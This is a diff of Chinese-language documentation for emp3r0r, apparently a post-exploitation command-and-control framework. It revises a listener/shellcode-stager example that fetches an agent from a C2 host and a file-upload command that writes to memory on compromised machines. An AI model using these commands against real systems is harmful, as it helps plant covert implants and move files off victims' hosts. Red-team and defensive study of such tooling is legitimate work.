@@ -28,7 +28,7 @@ emp3r0r 控制台是一个基于 [Cobra](https://github.com/spf13/cobra) 和 [Re
 
 ```bash
 listener --action start --stager /tmp/agent --loader /tmp/loader.bin --port 8080 --key my_secret_key --type http
-shellcode_stager --DOWNLOAD_HOST 10.0.0.10 --DOWNLOAD_PORT 8080
+shellcode_stager --DOWNLOAD_HOST <c2-ip> --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH / --DOWNLOAD_KEY my_secret_key --MODULE_PATH "" --DOWNLOADER_MODULE_PATH "" --LISTENER_TYPE HTTP
 ```
 
 对任何模块命令使用 `--help` 可查看标志和说明。
@@ -48,7 +48,7 @@ shellcode_stager --DOWNLOAD_HOST 10.0.0.10 --DOWNLOAD_PORT 8080
 | `cp <src> <dst>`                   | 在远程系统上复制文件。          |
 | `mv <src> <dst>`                   | 在远程系统上移动/重命名文件。   |
 | `get --path <remote_path>`         | 从 agent 下载文件到 C2 服务器。 |
-| `put --src <local> --dst <remote>` | 从 C2 服务器上传文件到 agent。  |
+| `put --src <local_file> --dst mem:///<remote_name>` | 从 C2 服务器上传文件到 agent。  |
 
 ## 网络命令
 
